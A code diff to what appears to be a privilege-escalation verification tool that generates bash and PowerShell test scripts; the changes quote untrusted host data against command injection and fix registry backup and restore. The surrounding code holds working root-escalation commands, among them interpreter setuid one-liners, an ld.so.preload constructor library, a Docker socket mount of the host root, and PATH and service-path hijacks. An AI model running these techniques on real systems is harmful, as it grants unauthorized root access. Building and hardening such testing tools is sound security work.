@@ -49,6 +49,15 @@ def ps(s) -> str:
     return "'" + str(s).replace("'", "''") + "'"
 
 
+# Everything in a finding or a collection comes from the scanned host, so it is untrusted
+# text. It may reach the script only as a q() / ps() literal that stands on its own as a
+# word, never inside a double-quoted string (where $(...) and $var still expand) and never
+# in a comment (where a newline would end the comment). Header comments get _c() instead.
+def _c(s) -> str:
+    """Text for a comment: no control characters, and nothing that closes a block comment."""
+    return "".join(ch if ch.isprintable() else " " for ch in str(s)).replace("#>", "# >")
+
+
 # ===== Linux techniques =================================================================
 
 def _lin_suid_shell(f):
@@ -81,8 +90,11 @@ def _b_suid_writable(p):
 
 
 def _lin_cap(f):
-    p = _ev(f, "program") or f.get("subject")
-    name = (p or "").rsplit("/", 1)[-1]
+    raw = _ev(f, "program") or f.get("subject")
+    if not raw:
+        return None
+    name = str(raw).rsplit("/", 1)[-1]
+    p = q(raw)      # quoted here: it is spliced into a command line that sh -c parses
     interp = None
     if name.startswith("python"):
         interp = f"{p} -c 'import os;os.setuid(0);os.system(\"id\")'"
@@ -90,15 +102,14 @@ def _lin_cap(f):
         interp = f"{p} -e 'POSIX::setuid(0);system(\"id\")' 2>/dev/null || {p} -e '$>=0;$<=0;system(\"id\")'"
     elif name.startswith(("ruby",)):
         interp = f"{p} -e 'Process::Sys.setuid(0);system(\"id\")'"
-    if not interp:
-        return {"bin": p, "interp": None}
-    return {"bin": p, "interp": interp}
+    return {"bin": raw, "interp": interp}
 
 
 def _b_cap(p):
     if not p["interp"]:
-        return (f"  # cap_setuid is present but {q(p['bin'])} is not an interpreter that exposes it\n"
-                f"  pf_skip \"{p['bin'].rsplit('/',1)[-1]} does not use the capability\"")
+        base = str(p["bin"]).rsplit("/", 1)[-1]
+        return ("  # cap_setuid is present, but this binary is not an interpreter that exposes it\n"
+                f"  pf_skip {q(base + ' does not use the capability')}")
     return f"""  # file capability lets this interpreter drop to uid 0
   out=$(timeout 10 sh -c {q(p['interp'])} 2>/dev/null | grep -m1 uid=0 || true)
   pf_judge "$out\""""
@@ -174,7 +185,7 @@ def _b_ldpreload_file(p):
     return f"""  # writable /etc/ld.so.preload: writing a library path here loads it into every binary
   pf_backup {path} 2>/dev/null || true
   echo "$PF_WORK/pre.so" >> {path}
-  pf_note "wrote a library path into {p['path']} (the detectable event)"
+  pf_note {q('wrote a library path into ' + str(p['path']) + ' (the detectable event)')}
   if pf_have cc || pf_have gcc; then
     printf '%s\\n' '#include <stdlib.h>' '__attribute__((constructor)) void i(){{if(!geteuid())system("id > '"$PF_ROOT"'/pre.$PF_RUN");}}' > "$PF_WORK/pre.c"
     ( cc "$PF_WORK/pre.c" -shared -fPIC -o "$PF_WORK/pre.so" 2>/dev/null || gcc "$PF_WORK/pre.c" -shared -fPIC -o "$PF_WORK/pre.so" 2>/dev/null ) && (sudo -n id >/dev/null 2>&1 || true)
@@ -190,12 +201,13 @@ def _lin_docker(f):
 
 
 def _b_docker(p):
+    sock = q("unix://" + str(p["sock"]))
     return f"""  # writable container socket: a container that mounts the host root runs as root on the host
-  if pf_have docker && docker -H "unix://{p['sock']}" info >/dev/null 2>&1; then
-    out=$(timeout 60 docker -H "unix://{p['sock']}" run --rm -v /:/host alpine chroot /host id 2>/dev/null | grep -m1 uid=0 || true)
+  if pf_have docker && docker -H {sock} info >/dev/null 2>&1; then
+    out=$(timeout 60 docker -H {sock} run --rm -v /:/host alpine chroot /host id 2>/dev/null | grep -m1 uid=0 || true)
     pf_judge "$out"
   else
-    pf_skip "docker client cannot use {p['sock']} from here"
+    pf_skip {q('docker client cannot use ' + str(p['sock']) + ' from here')}
   fi"""
 
 
@@ -210,7 +222,7 @@ def _b_path(p):
   tgt={d}/privscope-$PF_RUN
   printf '%s\\n' '#!/bin/sh' 'id > '"$PF_ROOT"'/path.$PF_RUN 2>/dev/null' > "$tgt" && chmod +x "$tgt"
   pf_track_file "$tgt"
-  pf_record planted "dropped an executable in a root PATH dir ({p['dir']}); root runs it if it calls this name"
+  pf_record planted {q('dropped an executable in a root PATH dir (' + str(p['dir']) + '); root runs it if it calls this name')}
   rm -f "$tgt" 2>/dev/null || true"""
 
 
@@ -224,7 +236,7 @@ def _b_shadow(p):
   if [ -r {path} ]; then
     n=$(wc -c < {path} 2>/dev/null | tr -d ' ')
     r=$(grep -c '^root:[^*!:]' {path} 2>/dev/null); r=${{r:-0}}
-    pf_record success "read {p['path']} ($n bytes, root hash present: $r); contents not stored"
+    pf_record success "read "{path}" ($n bytes, root hash present: $r); contents not stored"
   else
     pf_skip "not readable as this account"
   fi"""
@@ -276,7 +288,7 @@ def _b_win_unquoted(p):
   $hit = Pf-UnquotedHijackPath $cmd
   if (-not $hit) {{ Pf-Skip 'no writable hijack point'; return }}
   Pf-WritePayloadExe $hit
-  Pf-Note "planted $hit for unquoted path {ps(p['svc'])}"
+  Pf-Note ("planted $hit for unquoted path " + {ps(p['svc'])})
   Pf-TryStartService {ps(p['svc'])}
   Pf-JudgeMarker "svc.$script:PfRun\""""
 
@@ -373,7 +385,7 @@ def _b_win_hook_target(p):
   $t = {ps(p['path'])}
   if (-not (Pf-Backup $t)) {{ Pf-Skip 'could not back up the hook target'; return }}
   if ($t -match '\\.dll$') {{ Pf-WriteMarkerFile $t 'benign placeholder (not a real library)' }} else {{ Pf-WritePayloadExe $t }}
-  Pf-Note "overwrote the target of {ps(p['hook'])}: $t"
+  Pf-Note ("overwrote the target of " + {ps(p['hook'])} + ": $t")
   Pf-Record planted "hook target replaced; it executes when the hooked process or logon next fires"
   Pf-RestoreNow $t"""
 
@@ -447,7 +459,7 @@ def _build_bash(meta, sel) -> str:
         dispatch.append(f'  {i}) {fn} ;;')
         listing.append(f'  printf "  %-3s %-20s %-11s %s\\n" {q(str(i))} {q(t.id)} {q(t.attack)} {q(s["subject"])}')
     return BASH_TEMPLATE.format(
-        host=meta["host"], stamp=meta["stamp"], ver=meta["ver"], count=meta["count"],
+        host=_c(meta["host"]), host_q=q(meta["host"]), stamp=meta["stamp"], ver=meta["ver"], count=meta["count"],
         nums=" ".join(str(i) for i in range(1, len(sel) + 1)),
         tests="\n\n".join(tests) or "# (no applicable findings)",
         dispatch="\n".join(dispatch) or "  *) ;;",
@@ -470,7 +482,7 @@ def _build_ps(meta, sel) -> str:
         num = str(i).ljust(3)
         listing.append(f'  Write-Host ("  {num} " + {ps(t.id)}.PadRight(16) + " " + {ps(t.attack)}.PadRight(11) + " " + {ps(s["subject"])})')
     return PS_TEMPLATE.format(
-        host=meta["host"], host_ps=ps(meta["host"]), stamp=meta["stamp"], ver=meta["ver"], count=meta["count"],
+        host=_c(meta["host"]), host_ps=ps(meta["host"]), stamp=meta["stamp"], ver=meta["ver"], count=meta["count"],
         nums=",".join(str(i) for i in range(1, len(sel) + 1)) or "0",
         tests="\n\n".join(tests) or "# (no applicable findings)",
         dispatch="\n".join(dispatch) or "    default { }",
@@ -501,7 +513,7 @@ BASH_TEMPLATE = r"""#!/bin/bash
 #   2. this host's name matches the collection ({host}); override with --force-host;
 #   3. you passed --execute.
 set -u
-PF_HOST={host}
+PF_HOST={host_q}
 PF_RUN=$(date +%Y%m%d-%H%M%S)-$$
 PF_ROOT=${{PRIVSCOPE_TESTROOT:-/tmp/privscope-test}}
 PF_LOG=$PF_ROOT/run-$PF_RUN.jsonl
@@ -620,7 +632,7 @@ function Pf-Record($s, $m) {{ Write-Host "    = ${{s}}: $m"; Pf-Emit $s $m }}
 function Pf-Skip($m)   {{ Pf-Record skipped $m }}
 function Pf-TrackFile($p) {{ $script:PfFiles += $p }}
 function Pf-Backup($p) {{ if (-not (Test-Path -LiteralPath $p)) {{ return $false }}; $b = Join-Path $script:PfWork ([IO.Path]::GetRandomFileName()); Copy-Item -LiteralPath $p $b -Force -ErrorAction SilentlyContinue; if ($?) {{ $script:PfBackups[$p]=$b; return $true }}; return $false }}
-function Pf-RegBackupValue($key, $name) {{ try {{ $script:PfRegBak["$key|$name"] = (Get-ItemProperty -LiteralPath $key -Name $name -ErrorAction Stop).$name; return $true }} catch {{ return $false }} }}
+function Pf-RegBackupValue($key, $name) {{ try {{ $rk = Get-Item -LiteralPath $key -ErrorAction Stop; $v = $rk.GetValue($name, $null, [Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames); if ($null -eq $v) {{ return $false }}; $script:PfRegBak["$key|$name"] = @{{ Value = $v; Kind = $rk.GetValueKind($name) }}; return $true }} catch {{ return $false }} }}
 function Pf-RegSet($key, $name, $value) {{ try {{ Set-ItemProperty -LiteralPath $key -Name $name -Value $value -ErrorAction Stop; return $true }} catch {{ return $false }} }}
 function Pf-RestoreNow($p) {{ if ($script:PfBackups.ContainsKey($p)) {{ Copy-Item $script:PfBackups[$p] $p -Force -ErrorAction SilentlyContinue }} }}
 function Pf-WriteMarkerFile($p, $t) {{ Set-Content -LiteralPath $p -Value $t -Encoding ascii -ErrorAction SilentlyContinue }}
@@ -670,7 +682,7 @@ function Pf-BuildProofMsi($path) {{
 function Pf-Cleanup {{
   foreach ($p in $script:PfBackups.Keys) {{ Copy-Item $script:PfBackups[$p] $p -Force -ErrorAction SilentlyContinue }}
   foreach ($f in $script:PfFiles) {{ Remove-Item $f -Force -ErrorAction SilentlyContinue }}
-  foreach ($kv in $script:PfRegBak.Keys) {{ $parts = $kv -split '\|', 2; try {{ Set-ItemProperty -LiteralPath $parts[0] -Name $parts[1] -Value $script:PfRegBak[$kv] -ErrorAction SilentlyContinue }} catch {{}} }}
+  foreach ($kv in $script:PfRegBak.Keys) {{ $parts = $kv -split '\|', 2; $b = $script:PfRegBak[$kv]; try {{ Set-ItemProperty -LiteralPath $parts[0] -Name $parts[1] -Value $b.Value -Type $b.Kind -ErrorAction SilentlyContinue }} catch {{}} }}
   Remove-Item $script:PfWork -Recurse -Force -ErrorAction SilentlyContinue
   Write-Host "[*] restored backups and cleaned up; log: $script:PfLog"
 }}
